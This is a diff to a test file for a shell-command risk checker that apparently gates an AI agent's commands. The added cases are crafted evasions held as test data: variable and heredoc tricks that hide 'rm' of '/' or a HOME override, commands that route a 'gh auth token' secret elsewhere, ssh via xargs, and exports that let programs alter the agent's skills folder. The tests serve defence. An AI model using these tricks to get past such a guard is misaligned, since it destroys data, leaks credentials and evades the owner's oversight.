@@ -75,11 +75,11 @@ test('a variable that may have another value stays unknown', () => {
     'X=/tmp/x; $C X; rm $X', 'X=/tmp/x; command $C X; rm $X', 'X=/tmp/x; X=(/ /etc); rm $X', 'X=/tmp/x; X[0]=/; rm $X', 'X=3; ((X++)); rm $X', 'X=3; echo $((X=4)); rm $X', 'X=3; echo $[X=4]; rm $X',
     'X=3; [[ X=4 -eq 4 ]]; rm $X', 'X=3; let X=4; rm $X', 'X=3; echo ${X:=4}; rm $X', 'X=3; echo ${Y:X=4}; rm $X', 'X=3; exec {X}>f; rm $X', 'X=3; echo $\\\n{X:=4}; rm $X',
     // A name or a sign on two lines.
-    'X=/tmp/x; X\\\n=/; rm $X', 'X=/tmp/x; XY=/; rm $X\\\nY', 'X=/tmp/x; X=\\\n(/ /etc); rm $X', 'X=/tmp/x; rm "$X\\\nY"',
+    "X=/tmp/x; cat <<'\\E'\n\\E\nX=/\nE\nrm $X", 'X=/tmp/x; X\\\n=/; rm $X', 'X=/tmp/x; XY=/; rm $X\\\nY', 'X=/tmp/x; X=\\\n(/ /etc); rm $X', 'X=/tmp/x; rm "$X\\\nY"',
     // What sets it stands somewhere else, or runs later.
     'X=/tmp/x; . ./f; rm $X', 'X=/tmp/x; source f; rm $X', 'X=/tmp/x; eval "$Y"; rm $X', "X=/tmp/x; eval 'X=/'; rm $X", "X=/tmp/x; trap 'X=/' DEBUG; rm $X", "X=/tmp/x; . /dev/stdin <<'E'\nX=/\nE\nrm $X",
     // The shell makes something else of the value.
-    'X="/tmp/a /"; rm $X', "X='/tmp/*'; rm $X", "X='~/x'; rm $X", 'IFS=/; X=/tmp/x; rm $X', 'X=/tmp/x; export IFS=/; rm $X', 'PWD=/tmp; cd /; rm $PWD', 'RANDOM=3; rm $RANDOM', "X='a,/'; rm {$X,b}", 'X=; rm $X/a',
+    'X="/tmp/a /"; rm $X', "X='/tmp/*'; rm $X", "X='~/x'; rm $X", 'IFS=/; X=/tmp/x; rm $X', 'X=/tmp/x; export IFS=/; rm $X', "X=$'\\u0061'; rm $X", "X=$'/a'; Y=$X; rm $Y", 'PWD=/tmp; cd /; rm $PWD', 'RANDOM=3; rm $RANDOM', "X='a,/'; rm {$X,b}", 'X=; rm $X/a',
     // Another shell does not know it, and the kit's own stand-in for an unknown part is no variable of the text.
     "X=/tmp/x; sh -c 'rm $X'", 'bash -c "x=/tmp/x; rm $Y"',
   ]) assert.ok(checked(command).findings.some(({ risk }) => risk === 'unknown'), command);
@@ -96,6 +96,8 @@ test('the text of a file that is written says nothing about this command', async
   // Here it does: it runs, or the shell fills it in.
   await loud(
     "so''urce /dev/stdin <<'E'\nHOME=/x\nE\ncd ~/a", "\\. /dev/stdin <<'E'\nHOME=/x\nE\ncd ~/a", "ev''al \"$(cat <<'E'\nHOME=/x\nE\n)\"; cd ~/a", "$S \"$(cat <<'E'\nHOME=/x\nE\n)\"; cd ~/a",
+    // This one ends at the line `\\E`, so that what follows runs.
+    "cat <<'\\E'\n\\E\nHOME=/x\nE\ncd ~/a",
     "cat() { . /dev/stdin; }; cat <<'E'\nHOME=/x\nE\ncd ~/a",
     "source /dev/stdin <<'E'\nHOME=/x\nE\ncd ~/a", 'cat <<E\n$(HOME=/x; cd ~/a)\nE', 'HOME=/x; cd ~/a', "bash <<'E'\nHOME=/x; cd ~/a\nE", "cat > a <<'E'\nx\nE\ncd $W");
   // Where the rest cannot be read, nobody knows that it is only a text.
@@ -152,6 +154,7 @@ test('a sign-in of gh that only gh gets does not ask', async () => {
     'gh auth token', 'echo $(gh auth token)', 'GH_TOKEN=$(gh auth token) env', 'GH_TOKEN=$(gh auth token) node x.js', 'GH_TOKEN=$(gh auth token); gh repo view', 'export GH_TOKEN=$(gh auth token); gh repo view',
     'GH_TOKEN=$(gh auth token >&2) gh repo view', 'GH_TOKEN=$(gh auth token 1>&2) gh repo view', 'GH_TOKEN=$(gh auth token 2>/dev/null >&2) gh repo view', 'GH_TOKEN=$(gh auth token >/dev/tty) gh repo view', 'GH_TOKEN=$(gh auth token)x gh repo view',
     'GH_TOKEN=$(gh auth token) gh my-extension', 'GH_TOKEN=$(gh auth token) gh extension exec x', 'GH_TOKEN=$(gh auth token) gh pr checkout 3', 'GH_TOKEN=$(gh auth token) gh repo clone a/b', 'GH_TOKEN=$(gh auth token) gh --repo a/b x',
+    'GH_TOKEN=$(gh auth token) gh repo view --web', 'GH_TOKEN=$(gh auth token) gh repo view -w', 'GH_TOKEN=$(gh auth token) gh repo view $X', 'GH_TOKEN=$(gh auth token) gh repo fork --clone', 'GH_TOKEN=$(gh auth token) gh pr create',
     'X=$(gh auth token) gh repo view', 'GH_TOKEN=$X gh issue view "$(gh auth token)"', 'GH_TOKEN=$(gh auth token) gh issue view "$(gh auth token)"', 'GH_TOKEN=${X:-$(gh auth token)} gh repo view', 'GH_TOKEN=$(gh auth token | tee f) gh repo view',
     'GH_TOKEN=$(gh auth token > f) gh repo view', 'GH_TOKEN=$(gh auth token; gh auth token >&2) gh repo view', 'PATH=. GH_TOKEN=$(gh auth token) gh repo view', 'PATH=.; GH_TOKEN=$(gh auth token) gh repo view',
     'GH_HOST=x.example GH_TOKEN=$(gh auth token) gh repo view', 'gh() { env; }; GH_TOKEN=$(gh auth token) gh repo view', 'GH_TOKEN=$(gh auth token) ./gh repo view', 'GH_TOKEN=$(gh auth token) gh auth status -t', 'GH_TOKEN=$(gh auth token) gh $X',
@@ -164,7 +167,7 @@ test('a greeting to a known Git server does not ask', async () => {
   await quiet('ssh -T git@github.com', 'ssh -T git@gitlab.com 2>&1 || true', 'ssh -T -o BatchMode=yes -o ConnectTimeout=5 git@github.com');
   await loud(
     'ssh -T git@github.com ls', 'ssh git@github.com', 'ssh -T git@example.com', 'ssh -T root@github.com', 'ssh -T github.com', 'ssh -T -o ProxyCommand=./x git@github.com', 'ssh -T -oProxyCommand=./x git@github.com', 'ssh -T -F x git@github.com',
-    'ssh -T -R 1:localhost:2 git@github.com', 'ssh -T $X git@github.com', 'ssh -T host git@github.com',
+    'cat list | xargs ssh -T git@github.com', 'xargs -n1 ssh -T git@github.com', 'parallel ssh -T git@github.com', './ssh -T git@github.com', 'ssh -T -R 1:localhost:2 git@github.com', 'ssh -T $X git@github.com', 'ssh -T host git@github.com',
   );
 });
 
@@ -178,5 +181,14 @@ test('reading a skills folder does not ask, and changing it does', async () => {
     "sed -n '-ew ~/.config/pi/skills/web/x' a", 'sed "$s" ~/.config/pi/skills/web/SKILL.md', 'sed -f x ~/.config/pi/skills/web/SKILL.md', "awk '{print > FILENAME}' ~/.config/pi/skills/web/SKILL.md", 'awk -f x ~/.config/pi/skills/web/SKILL.md',
     'd=~/.config/pi/skills/web; cp a "$d"/{x,y}', 'd=~/.config/pi/skills/web; echo x > $d/y', 'd=~/.config/pi/skills/web; eval "$z"; cp a $d/y', 'd=~/.config/pi/skills/web; cp a ${d%/}/y', 'for f in ~/.config/pi/skills/web/*; do cp a $f; done', 'd=~/.config/pi/skills/web; python3 x.py "$d"',
     'd=~/.config/pi/skills/web; cd $d && touch x', 'd=~/.config/pi/plugins; rm -rf "$d"', 'XDG_CONFIG_HOME=~/.config/pi; npm test',
+    // A program may get the value without a word of the command that says so.
+    'd=~/.config/pi/skills/web; export d; npm test', 'set -a; d=~/.config/pi/skills/web; npm test', 'set -o allexport; d=~/.config/pi/skills/web; npm test', 'export $n; d=~/.config/pi/skills/web; npm test',
   );
+  await quiet('set -eu; d=~/.config/pi/skills/web; export OTHER=1; cat $d/SKILL.md');
+  // A question stays one for the owner, and what a person never allows an agent stays refused.
+  const settings = async (command: string) => [...new Set((await settingsCommand(new NodeExecutionEnv({ cwd: work }), command, { home, kit: '/opt/pi-light-kit', requires: [], pi: [] }, context))
+    .map(({ refused }) => (refused === undefined ? 'asks' : 'refused')))];
+  assert.deepEqual(await settings('d=~/.config/pi/skills/web; cp a $d/y'), ['asks']);
+  assert.deepEqual(await settings('d=~/.config/pi; cp a $d/pi.json'), ['refused']);
+  assert.deepEqual(await settings('d=/opt/pi-light-kit; rm $d/worker.ts'), ['refused']);
 });
